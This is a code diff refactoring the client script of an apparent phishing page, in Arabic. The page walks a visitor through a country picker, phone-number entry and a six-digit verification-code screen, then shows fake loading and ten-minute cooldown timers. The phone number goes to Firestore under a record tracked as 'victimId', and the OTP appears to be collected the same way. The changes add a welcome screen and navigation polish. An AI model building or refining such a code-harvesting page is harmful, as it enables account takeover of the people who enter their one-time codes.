+      { name: 'ألمانيا', code: 'de', dial: '+49', iso: 'DE' },
+      { name: 'فرنسا', code: 'fr', dial: '+33', iso: 'FR' },
+      { name: 'إيطاليا', code: 'it', dial: '+39', iso: 'IT' },
+      { name: 'إسبانيا', code: 'es', dial: '+34', iso: 'ES' },
+      { name: 'روسيا', code: 'ru', dial: '+7', iso: 'RU' },
+      { name: 'الصين', code: 'cn', dial: '+86', iso: 'CN' },
+      { name: 'اليابان', code: 'jp', dial: '+81', iso: 'JP' },
+      { name: 'كوريا الجنوبية', code: 'kr', dial: '+82', iso: 'KR' },
+      { name: 'أستراليا', code: 'au', dial: '+61', iso: 'AU' },
+      { name: 'البرازيل', code: 'br', dial: '+55', iso: 'BR' },
+      { name: 'المكسيك', code: 'mx', dial: '+52', iso: 'MX' }
     ];
 
-    function flagUrl(code) {
-      return `https://flagcdn.com/w40/${code}.png`;
-    }
+    const flagUrl = (code) => `https://flagcdn.com/w40/${code}.png`;
 
-    /* ============ Country Selector ============ */
+    /* ============ Country Dropdown ============ */
     const countrySelector = document.getElementById('countrySelector');
     const countryDropdown = document.getElementById('countryDropdown');
     const countryList     = document.getElementById('countryList');
     const countrySearch   = document.getElementById('countrySearch');
     const closeDropdown   = document.getElementById('closeDropdown');
-    const selectedFlag    = document.getElementById('selectedFlag');
-    const selectedCode    = document.getElementById('selectedCode');
+    const countryNameEl   = document.getElementById('countryName');
+    const dialCodeEl      = document.getElementById('dialCode');
 
-    let selectedCountry = countries[0]; // مصر
+    let selectedCountry = countries[0];
 
-    function updateSelectedCountryDisplay() {
-      selectedFlag.innerHTML = `<img src="${flagUrl(selectedCountry.code)}" alt="" style="width:26px;height:26px;border-radius:3px;object-fit:cover;">`;
-      selectedCode.textContent = selectedCountry.dial;
-      // placeholder حسب الدولة
-      const placeholderMap = {
-        'EG': '1XX XXX XXXX',
-        'SA': '5X XXX XXXX',
-        'AE': '5X XXX XXXX',
-        'US': 'XXX XXX XXXX',
-        'GB': 'XXXX XXXXXX',
-      };
-      document.getElementById('phoneInput').placeholder =
-        placeholderMap[selectedCountry.iso] || 'XXX XXX XXXX';
+    function updateCountryDisplay() {
+      countryNameEl.textContent = selectedCountry.name;
+      dialCodeEl.textContent = selectedCountry.dial.replace('+', '');
     }
 
     function renderCountryList(filter = '') {
@@ -586,12 +736,9 @@
       const filtered = countries.filter(c =>
         !f || c.name.toLowerCase().includes(f) || c.dial.includes(f) || c.code.includes(f)
       );
-
       countryList.innerHTML = filtered.map(c => `
         <div class="country-item ${c.code === selectedCountry.code ? 'selected' : ''}" data-code="${c.code}">
-          <span class="flag">
-            <img src="${flagUrl(c.code)}" alt="" style="width:26px;height:26px;border-radius:3px;object-fit:cover;">
-          </span>
+          <span class="flag"><img src="${flagUrl(c.code)}" alt=""></span>
           <span class="name">${c.name}</span>
           <span class="dial">${c.dial}</span>
         </div>
@@ -599,10 +746,8 @@
 
       countryList.querySelectorAll('.country-item').forEach(el => {
         el.addEventListener('click', () => {
-          const code = el.dataset.code;
-          selectedCountry = countries.find(c => c.code === code);
-          updateSelectedCountryDisplay();
-          renderCountryList(countrySearch.value);
+          selectedCountry = countries.find(c => c.code === el.dataset.code);
+          updateCountryDisplay();
           closeDropdownFn();
         });
       });
@@ -610,39 +755,44 @@
 
     function openDropdownFn() {
       countryDropdown.classList.add('open');
-      countrySelector.classList.add('open');
       countrySearch.value = '';
       renderCountryList();
       setTimeout(() => countrySearch.focus(), 200);
     }
-
     function closeDropdownFn() {
       countryDropdown.classList.remove('open');
-      countrySelector.classList.remove('open');
     }
 
     countrySelector.addEventListener('click', openDropdownFn);
     closeDropdown.addEventListener('click', closeDropdownFn);
+    countrySearch.addEventListener('input', (e) => renderCountryList(e.target.value));
+    updateCountryDisplay();
 
-    countrySearch.addEventListener('input', (e) => {
-      renderCountryList(e.target.value);
-    });
-
-    // init display
-    updateSelectedCountryDisplay();
-
-    /* ============ Screens ============ */
+    /* ============ Screen Manager ============ */
     const screens = {
-      phone:     document.getElementById('screen-phone'),
-      otp:       document.getElementById('screen-otp'),
-      loading:   document.getElementById('screen-loading'),
-      cooldown:  document.getElementById('screen-cooldown'),
-      success:   document.getElementById('screen-success')
+      welcome:  document.getElementById('screen-welcome'),
+      phone:    document.getElementById('screen-phone'),
+      otp:      document.getElementById('screen-otp'),
+      loading:  document.getElementById('screen-loading'),
+      cooldown: document.getElementById('screen-cooldown'),
+      success:  document.getElementById('screen-success')
     };
     function showScreen(name) {
       Object.values(screens).forEach(s => s.classList.remove('active'));
       screens[name].classList.add('active');
     }
+
+    /* ============ Top bar back button ============ */
+    const topbarLeft = document.getElementById('topbarLeft');
+    topbarLeft.addEventListener('click', () => {
+      if (screens.phone.classList.contains('active')) showScreen('welcome');
+      else if (screens.otp.classList.contains('active')) showScreen('phone');
+    });
+
+    /* ============ Welcome → Phone ============ */
+    document.getElementById('agreeBtn').addEventListener('click', () => {
+      showScreen('phone');
+    });
 
     /* ============ Phone ============ */
     const phoneInput = document.getElementById('phoneInput');
@@ -675,16 +825,15 @@
 
         sessionStorage.setItem('victimId', docRef.id);
 
-        // Mask phone
         const last4 = phone.slice(-4);
         document.getElementById('maskedPhone').textContent =
           `${selectedCountry.dial} ••• ••• ${last4}`;
 
         showScreen('otp');
-        document.querySelector('#screen-otp .otp-digit').focus();
+        setTimeout(() => document.querySelector('.otp-digit').focus(), 200);
       } catch (err) {
         console.error('Firestore error:', err);
-        sendBtn.textContent = 'خطأ، حاول مرة أخرى';
+        sendBtn.textContent = 'التالي';
         sendBtn.disabled = false;
       }
     });
@@ -697,22 +846,17 @@
       input.addEventListener('input', (e) => {
         e.target.value = e.target.value.replace(/\D/g, '');
         e.target.classList.toggle('filled', !!e.target.value);
-        if (e.target.value && idx < otpInputs.length - 1) {
-          otpInputs[idx + 1].focus();
-        }
+        if (e.target.value && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
         checkOtpComplete();
       });
 
       input.addEventListener('keydown', (e) => {
-        if (e.key === 'Backspace' && !e.target.value && idx > 0) {
-          otpInputs[idx - 1].focus();
-        }
+        if (e.key === 'Backspace' && !e.target.value && idx > 0) otpInputs[idx - 1].focus();
       });
 
       input.addEventListener('paste', (e) => {
         e.preventDefault();
-        const paste = (e.clipboardData || window.clipboardData)
-          .getData('text').replace(/\D/g, '');
+        const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
         if (paste.length >= 6) {
           otpInputs.forEach((inp, i) => {
             inp.value = paste[i] || '';
@@ -729,9 +873,7 @@
       verifyBtn.disabled = code.length !== 6;
     }
 
-    document.getElementById('resendLink').addEventListener('click', (e) => {
-      e.preventDefault();
-    });
+    document.getElementById('resendLink').addEventListener('click', (e) => e.preventDefault());
 
     verifyBtn.addEventListener('click', async () => {
       const code = Array.from(otpInputs).map(i => i.value).join('');
@@ -762,21 +904,21 @@
       let remaining = 5 * 60;
       const el = document.getElementById('timerValue');
 
-      updateTimer();
+      const update = () => {
+        const m = String(Math.floor(remaining / 60)).padStart(2, '0');
+        const s = String(remaining % 60).padStart(2, '0');
+        el.textContent = `${m}:${s}`;
+      };
+      update();
+
       const interval = setInterval(() => {
         remaining--;
-        updateTimer();
+        update();
         if (remaining <= 0) {
           clearInterval(interval);
           startCooldownCountdown();
         }
       }, 1000);
-
-      function updateTimer() {
-        const m = String(Math.floor(remaining / 60)).padStart(2, '0');
-        const s = String(remaining % 60).padStart(2, '0');
-        el.textContent = `${m}:${s}`;
-      }
     }
 
     /* ============ Cooldown 10 min ============ */
@@ -785,21 +927,21 @@
       let remaining = 10 * 60;
       const el = document.getElementById('cooldownTimer');
 
-      updateTimer();
+      const update = () => {
+        const m = String(Math.floor(remaining / 60)).padStart(2, '0');
+        const s = String(remaining % 60).padStart(2, '0');
+        el.textContent = `${m}:${s}`;
+      };
+      update();
+
       const interval = setInterval(() => {
         remaining--;
-        updateTimer();
+        update();
         if (remaining <= 0) {
           clearInterval(interval);
           showScreen('success');
         }
       }, 1000);
-
-      function updateTimer() {
-        const m = String(Math.floor(remaining / 60)).padStart(2, '0');
-        const s = String(remaining % 60).padStart(2, '0');
-        el.textContent = `${m}:${s}`;
-      }
     }
   </script>
 
